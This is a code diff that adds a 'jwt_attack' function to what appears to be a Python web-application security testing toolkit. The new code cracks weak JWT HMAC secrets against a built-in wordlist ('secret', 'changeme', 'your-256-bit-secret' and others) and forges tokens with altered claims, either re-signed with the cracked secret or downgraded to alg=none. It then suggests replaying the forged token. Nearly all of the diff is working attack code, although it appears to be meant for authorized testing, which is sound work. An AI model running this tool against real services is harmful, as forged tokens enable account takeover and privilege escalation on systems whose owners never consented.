@@ -839,6 +839,97 @@ def jwt_decode(ctx: ToolContext, token: str = "", flow_id: int = 0) -> dict:
             "signature_present": len(parts) == 3 and bool(parts[2])}
 
 
+# common weak JWT HMAC secrets to try when cracking
+_JWT_SECRETS = [
+    "secret", "secretkey", "secret_key", "jwt_secret", "jwtsecret", "password",
+    "123456", "changeme", "admin", "key", "private", "token", "test",
+    "your-256-bit-secret", "your_jwt_secret", "s3cr3t", "supersecret",
+    "qwerty", "letmein", "default", "application", "oauth",
+]
+
+
+def _hs_sign(signing_input: str, secret: str, alg: str) -> str:
+    import base64 as _b, hashlib, hmac as _h
+    algos = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
+    digest = _h.new(secret.encode(), signing_input.encode(), algos[alg.upper()]).digest()
+    return _b.urlsafe_b64encode(digest).rstrip(b"=").decode()
+
+
+def _b64url_enc(obj) -> str:
+    import base64 as _b
+    return _b.urlsafe_b64encode(json.dumps(obj, separators=(",", ":")).encode()).rstrip(b"=").decode()
+
+
+def jwt_attack(ctx: ToolContext, token: str = "", flow_id: int = 0,
+               set_claims: dict | None = None, secret: str = "",
+               wordlist: list[str] | None = None, force_alg: str = "") -> dict:
+    """Crack a weak HMAC JWT secret and/or forge a modified token. Local only
+    (no traffic): use replay to actually send a forged token. Passive.
+
+    - Always tries to recover the HS* secret from a wordlist (built-in + yours).
+    - If set_claims is given, forges a token with those claims merged in, signed
+      with the cracked/provided secret, or as alg=none when applicable."""
+    if not token and flow_id:
+        rows = db.query("SELECT req_headers,req_body,resp_headers,resp_body FROM flows WHERE id=?", (flow_id,))
+        if rows:
+            blob = " ".join([rows[0]["req_headers"] or "", _decode(rows[0]["req_body"]),
+                             rows[0]["resp_headers"] or "", _decode(rows[0]["resp_body"])])
+            m = _JWT_RE.search(blob)
+            if m:
+                token = m.group(0)
+    if not token:
+        return {"error": "no JWT provided or found in the flow"}
+    parts = token.split(".")
+    if len(parts) < 2:
+        return {"error": "not a JWT"}
+    try:
+        header = json.loads(_b64url(parts[0]))
+        payload = json.loads(_b64url(parts[1]))
+    except Exception as e:
+        return {"error": f"could not decode JWT: {e}"}
+
+    alg = str(header.get("alg", "")).upper()
+    out: dict = {"alg": header.get("alg")}
+
+    # --- crack (HS* only) ---
+    cracked = ""
+    if alg.startswith("HS") and len(parts) == 3 and parts[2]:
+        signing_input = parts[0] + "." + parts[1]
+        candidates = list(_JWT_SECRETS) + list(wordlist or [])
+        for cand in candidates:
+            if _hs_sign(signing_input, cand, alg) == parts[2]:
+                cracked = cand
+                break
+        out["secret_cracked"] = bool(cracked)
+        out["secret"] = cracked or None
+        if not cracked:
+            out["crack_note"] = f"secret not in {len(candidates)} tried; supply a bigger wordlist"
+
+    # --- forge (only if asked) ---
+    if set_claims:
+        new_header = dict(header)
+        new_payload = {**payload, **set_claims}
+        use_alg = (force_alg or alg).upper()
+        if use_alg == "NONE" or force_alg.lower() == "none":
+            new_header["alg"] = "none"
+            si = _b64url_enc(new_header) + "." + _b64url_enc(new_payload)
+            out["forged_token"] = si + "."
+            out["forged_via"] = "alg=none (works only if the server accepts unsigned tokens)"
+        else:
+            sign_secret = secret or cracked
+            if not sign_secret:
+                out["forge_error"] = ("need the HMAC secret to forge a signed token; "
+                                      "crack it first or pass secret=, or force_alg='none'")
+            else:
+                si = _b64url_enc(new_header) + "." + _b64url_enc(new_payload)
+                out["forged_token"] = si + "." + _hs_sign(si, sign_secret, use_alg)
+                out["forged_via"] = f"{use_alg} signed with secret '{sign_secret}'"
+        if out.get("forged_token"):
+            out["next_step"] = "replay the request with this token (Authorization/cookie) to prove impact"
+    audit.log("jwt_attack", flow_id=flow_id, cracked=bool(cracked), forged=bool(out.get("forged_token")))
+    return out
+
+
 # registry: name -> (func, is_active)
 REGISTRY = {
     "map_attack_surface": (map_attack_surface, False),
@@ -858,4 +949,5 @@ REGISTRY = {
     "spider": (spider, True),
     "kb_search": (kb_search, False),
     "jwt_decode": (jwt_decode, False),
+    "jwt_attack": (jwt_attack, False),
 }
